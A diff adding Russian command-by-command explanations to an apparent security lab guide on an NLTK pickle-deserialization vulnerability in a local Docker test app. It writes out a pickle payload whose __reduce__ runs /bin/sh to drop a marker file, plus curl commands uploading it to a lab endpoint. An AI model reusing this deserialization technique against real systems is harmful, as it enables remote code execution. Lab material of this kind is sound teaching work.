@@ -53,6 +53,14 @@ curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json
 curl -sS http://127.0.0.1:8001/ | grep -Ein '<form|type=.file|enctype=.multipart/form-data|model|upload'
 ```
 
+**Пояснение каждой команды:**
+
+- `curl -sS -i http://127.0.0.1:8001/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers.
+- `curl -sS -i http://127.0.0.1:8001/api/docs/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/api/docs/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers.
+- `curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/api/v1/openapi.json`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers.
+- `curl -sS http://127.0.0.1:8001/ | grep -Ein '<form|type=.file|enctype=.multipart/form-data|model|upload'` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/`. `-sS` скрывает progress meter и показывает ошибки.
+
+
 Если пользовательский интерфейс не предоставляет импорт NLTK-модели, зафиксируйте это как ограничение Blackbox. Следующая проверка относится к изолированному upstream fixture endpoint и не доказывает достижимость через обычную бизнес-функцию.
 
 
@@ -76,6 +84,14 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "im
 docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -m pip show nltk
 docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabCveTests
 ```
+
+**Пояснение каждой команды:**
+
+- `rg -n "nltk|TransitionParser|pickle_load|insecure_nltk_model_import" requirements*.txt Dockerfile* config transfer scripts` — `rg` ищет вызов/функцию в исходниках и показывает файл/строку.
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import nltk; print('NLTK_VERSION=', nltk.__version__)"` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере.
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -m pip show nltk` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере.
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabCveTests` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере; `manage.py test` запускает названный regression test.
+
 
 rg показывает места объявления зависимости и вызова sink; Python-команды выводят версию и metadata пакета; тестовый класс подтверждает уязвимое поведение ветки broken, а не исправление.
 
@@ -113,6 +129,25 @@ curl -sS -D lab06-nltk.headers -o lab06-nltk.json -b reader.cookies -F 'model=@l
 rm -f lab06-benign-model.pkl
 ```
 
+**Пояснение каждой команды:**
+
+- `python3 - <<'PY'` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `import pickle` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `import subprocess` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `class Marker:` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `def __reduce__(self):` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `return subprocess.check_output, (` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `["/bin/sh", "-c", "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"],` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `)` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `with open("lab06-benign-model.pkl", "wb") as stream:` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `pickle.dump(Marker(), stream)` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `PY` — Выполняет указанную проверку в рамках текущего шага; область действия ограничена локальным тестовым стендом.
+- `file lab06-benign-model.pkl` — `file` определяет фактический тип файла по содержимому.
+- `sha256sum lab06-benign-model.pkl` — `sha256sum` вычисляет SHA-256 артефактов для поля доказательств.
+- `curl -sS -D lab06-nltk.headers -o lab06-nltk.json -b reader.cookies -F 'model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/_lab/cve/nltk-model/`. `-sS` скрывает progress meter и показывает ошибки; `-D` сохраняет headers; `-o` сохраняет body; `-b` отправляет cookies из jar; `-F` отправляет multipart/form-data.
+- `rm -f lab06-benign-model.pkl` — `rm -f` удаляет только перечисленные временные артефакты.
+
+
 Ожидается JSON с `deserialization_path=TransitionParser.parse` и proof `NLTK-CVE-78683-OK`. Handler удаляет marker в блоке finally. Payload создаёт только один фиксированный временный файл; не используйте чужие pickle, чтение файлов, секретов или сетевые вызовы.
 
 
@@ -127,6 +162,13 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "im
 docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabCveTests
 curl.exe -sS -i -b reader.cookies -F "model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream" http://127.0.0.1:8000/_lab/cve/nltk-model/
 ```
+
+**Пояснение каждой команды:**
+
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import nltk; print('NLTK:', nltk.__version__)"` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере.
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabCveTests` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере; `manage.py test` запускает названный regression test.
+- `curl.exe -sS -i -b reader.cookies -F "model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream" http://127.0.0.1:8000/_lab/cve/nltk-model/` — Отправляет HTTP-запрос на `http://127.0.0.1:8000/_lab/cve/nltk-model/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers; `-b` отправляет cookies из jar; `-F` отправляет multipart/form-data.
+
 
 Тест на broken проверяет намеренно уязвимый путь. HTTP 404 на защищённом порту подтверждает только изоляцию endpoint; исправление подтверждается обновлением NLTK до поддерживаемой исправленной версии и отдельным regression test, который не допускает небезопасную десериализацию.
 
